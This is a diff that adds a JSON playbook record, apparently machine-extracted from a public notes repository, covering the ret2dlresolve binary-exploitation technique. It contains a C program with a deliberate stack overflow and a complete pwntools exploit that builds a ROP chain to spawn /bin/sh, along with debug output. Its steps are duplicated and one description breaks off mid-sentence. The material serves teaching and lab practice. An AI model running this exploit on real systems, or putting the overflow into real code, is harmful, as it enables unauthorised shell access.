@@ -1,0 +1,190 @@
+{
+  "id": "ir0nstone-cybersec-notes-27dcef4d18b2",
+  "technique_id": "TECH-4482A6197B035CFD",
+  "name": "Exploitation",
+  "category": "misc",
+  "schema_category": "miscellaneous",
+  "subcategory": "general",
+  "platform": "Unknown",
+  "difficulty": "",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "Python"
+  ],
+  "description": "To display an example program, we will use the example given on the pwntools entry for ret2dlresolve:",
+  "concept": "To display an example program, we will use the example given on the pwntools entry for ret2dlresolve:",
+  "objective": "Reproduce the documented solution for Exploitation and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Source",
+    "Exploitation",
+    "Final Exploit"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "not stated"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "ir0nstone/cybersec-notes",
+    "url": "https://github.com/ir0nstone/cybersec-notes/blob/9606cbb4d8cbef2cc7f33cc85e3391d218e576fa/binexp/stack/ret2dlresolve/exploitation.md",
+    "author": "ir0nstone",
+    "license": "GPL",
+    "path": "binexp/stack/ret2dlresolve/exploitation.md",
+    "commit": "9606cbb4d8cbef2cc7f33cc85e3391d218e576fa",
+    "retrieved_at": "2026-11-26T11:51:10.929921+00:00",
+    "content_sha256": "b94009164f6df1100fcd1b642d395b09082068745c7f771e3e3b49c2498fbe0a",
+    "usage_note": "Derived methodology; source repository license: GPL.",
+    "playbook_sha256": "fc8ae6f8c5b4a0285d539a56f4b0a8a5d4d9500db410306fd7ce41b3470866e2",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 2,
+      "passed": 2,
+      "failed": 0,
+      "skipped": 1,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/ir0nstone/cybersec-notes/blob/9606cbb4d8cbef2cc7f33cc85e3391d218e576fa/binexp/stack/ret2dlresolve/exploitation.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/ir0nstone/cybersec-notes/blob/9606cbb4d8cbef2cc7f33cc85e3391d218e576fa/binexp/stack/ret2dlresolve/exploitation.md"
+  ],
+  "source_repository": "ir0nstone/cybersec-notes",
+  "author": "ir0nstone",
+  "license": "GPL",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 2/2 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T11:51:10.929941+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "Exploitation",
+      "general",
+      "Unknown"
+    ],
+    "services": [],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "source",
+      "phase": "exploitation",
+      "title": "Source",
+      "action": "To display an example program, we will use the example given on the pwntools entry for ret2dlresolve:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#include \nvoid vuln(void){\n    char buf[64];\n    read(STDIN_FILENO, buf, 200);\n}\nint main(int argc, char** argv){\n    vuln();\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "Exploitation",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploitation",
+      "phase": "exploitation",
+      "title": "Exploitation",
+      "action": "pwntools contains a fancy Ret2dlresolvePayload that can automate the majority of our exploit: Let's use rop.dump() to break down what's happening. As we expected - it's a read followed by a call to plt_init with the parameter 0x0804ce24. Our fake structures are being read in at 0x804ce00. The logging at the top tells us where all the structures are placed. Now we know where the fake structures are placed. Since I ran the script with the DEBUG parameter, I'll check what gets sent. system is being",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "# create the dlresolve object\ndlresolve = Ret2dlresolvePayload(elf, symbol='system', args=['/bin/sh'])\n\nrop.raw('A' * 76)\nrop.read(0, dlresolve.data_addr)             # read to where we want to write the fake structures\nrop.ret2dlresolve(dlresolve)                 # call .plt and dl-resolve() with the correct, calculated reloc_offset\n\np.sendline(rop.chain())\np.sendline(dlresolve.payload)                # now the read is called and we pass all the relevant structures in",
+      "language": "python",
+      "tool": "",
+      "expected": "[DEBUG] PLT 0x8049030 read\n[DEBUG] PLT 0x8049040 __libc_start_main\n[DEBUG] Symtab: 0x804820c\n[DEBUG] Strtab: 0x804825c\n[DEBUG] Versym: 0x80482a6\n[DEBUG] Jmprel: 0x80482d8\n[DEBUG] ElfSym addr: 0x804ce0c\n[DEBUG] ElfRel addr: 0x804ce1c\n[DEBUG] Symbol name addr: 0x804ce00\n[DEBUG] Version index addr: 0x8048c26\n[DEBUG] Data addr: 0x804ce00\n[DEBUG] PLT_INIT: 0x8049020\n[*] 0x0000:          b'AAAA' 'AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA'\n    [...]\n    0x004c:        0x8049030 read(0, 0x804ce00)\n    0x0050:        0x804921a  pop edi; pop ebp; ret\n    0x0054:              0x0 arg0\n    0x0058:        0x804ce00 arg1\n    0x005c:        0x8049020 [plt_init] system(0x804ce24)\n    0x0060:           0x4b44 [dlresolve index]\n    0x0064:          b'zaab' \n    0x0068:        0x804ce24 arg0\n...\n[DEBUG] ElfSym addr: 0x804ce0c\n[DEBUG] ElfRel addr: 0x804ce1c\n[DEBUG] Symbol name addr: 0x804ce00\n...\n00000000  73 79 73 74  65 6d 00 61  63 61 61 61  a4 4b 00 00  │syst│em·a│caaa│·K··│\n00000010  00 00 00 00  00 00 00 00  00 00 00 00  00 ce 04 08  │····│····│····│····│\n00000020  07 c0 04 00  2f 62 69 6e  2f 73 68 00  0a           │····│/bin│/sh·",
+      "next_step": "Final Exploit",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "final-exploit",
+      "phase": "exploitation",
+      "title": "Final Exploit",
+      "action": "Perform the documented Final Exploit step.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\n\nelf = context.binary = ELF('./vuln', checksec=False)\np = elf.process()\nrop = ROP(elf)\n\n# create the dlresolve object\ndlresolve = Ret2dlresolvePayload(elf, symbol='system', args=['/bin/sh'])\n\nrop.raw('A' * 76)\nrop.read(0, dlresolve.data_addr) # read to where we want to write the fake structures\nrop.ret2dlresolve(dlresolve)     # call .plt and dl-resolve() with the correct, calculated reloc_offset\n\nlog.info(rop.dump())\n\np.sendline(rop.chain())\np.sendline(dlresolve.payload)    # now the read is called and we pass all the relevant structures in\n\np.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "source",
+      "phase": "exploitation",
+      "title": "Source",
+      "action": "To display an example program, we will use the example given on the pwntools entry for ret2dlresolve:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#include \nvoid vuln(void){\n    char buf[64];\n    read(STDIN_FILENO, buf, 200);\n}\nint main(int argc, char** argv){\n    vuln();\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "Exploitation",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploitation",
+      "phase": "exploitation",
+      "title": "Exploitation",
+      "action": "pwntools contains a fancy Ret2dlresolvePayload that can automate the majority of our exploit: Let's use rop.dump() to break down what's happening. As we expected - it's a read followed by a call to plt_init with the parameter 0x0804ce24. Our fake structures are being read in at 0x804ce00. The logging at the top tells us where all the structures are placed. Now we know where the fake structures are placed. Since I ran the script with the DEBUG parameter, I'll check what gets sent. system is being",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "# create the dlresolve object\ndlresolve = Ret2dlresolvePayload(elf, symbol='system', args=['/bin/sh'])\n\nrop.raw('A' * 76)\nrop.read(0, dlresolve.data_addr)             # read to where we want to write the fake structures\nrop.ret2dlresolve(dlresolve)                 # call .plt and dl-resolve() with the correct, calculated reloc_offset\n\np.sendline(rop.chain())\np.sendline(dlresolve.payload)                # now the read is called and we pass all the relevant structures in",
+      "language": "python",
+      "tool": "",
+      "expected": "[DEBUG] PLT 0x8049030 read\n[DEBUG] PLT 0x8049040 __libc_start_main\n[DEBUG] Symtab: 0x804820c\n[DEBUG] Strtab: 0x804825c\n[DEBUG] Versym: 0x80482a6\n[DEBUG] Jmprel: 0x80482d8\n[DEBUG] ElfSym addr: 0x804ce0c\n[DEBUG] ElfRel addr: 0x804ce1c\n[DEBUG] Symbol name addr: 0x804ce00\n[DEBUG] Version index addr: 0x8048c26\n[DEBUG] Data addr: 0x804ce00\n[DEBUG] PLT_INIT: 0x8049020\n[*] 0x0000:          b'AAAA' 'AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA'\n    [...]\n    0x004c:        0x8049030 read(0, 0x804ce00)\n    0x0050:        0x804921a  pop edi; pop ebp; ret\n    0x0054:              0x0 arg0\n    0x0058:        0x804ce00 arg1\n    0x005c:        0x8049020 [plt_init] system(0x804ce24)\n    0x0060:           0x4b44 [dlresolve index]\n    0x0064:          b'zaab' \n    0x0068:        0x804ce24 arg0\n...\n[DEBUG] ElfSym addr: 0x804ce0c\n[DEBUG] ElfRel addr: 0x804ce1c\n[DEBUG] Symbol name addr: 0x804ce00\n...\n00000000  73 79 73 74  65 6d 00 61  63 61 61 61  a4 4b 00 00  │syst│em·a│caaa│·K··│\n00000010  00 00 00 00  00 00 00 00  00 00 00 00  00 ce 04 08  │····│····│····│····│\n00000020  07 c0 04 00  2f 62 69 6e  2f 73 68 00  0a           │····│/bin│/sh·",
+      "next_step": "Final Exploit",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "final-exploit",
+      "phase": "exploitation",
+      "title": "Final Exploit",
+      "action": "Perform the documented Final Exploit step.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\n\nelf = context.binary = ELF('./vuln', checksec=False)\np = elf.process()\nrop = ROP(elf)\n\n# create the dlresolve object\ndlresolve = Ret2dlresolvePayload(elf, symbol='system', args=['/bin/sh'])\n\nrop.raw('A' * 76)\nrop.read(0, dlresolve.data_addr) # read to where we want to write the fake structures\nrop.ret2dlresolve(dlresolve)     # call .plt and dl-resolve() with the correct, calculated reloc_offset\n\nlog.info(rop.dump())\n\np.sendline(rop.chain())\np.sendline(dlresolve.payload)    # now the read is called and we pass all the relevant structures in\n\np.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "pwntools",
+    "checksec"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T11:51:11.209663+00:00",
+  "updated_at": "2026-11-26T11:51:11.209677+00:00"
+}
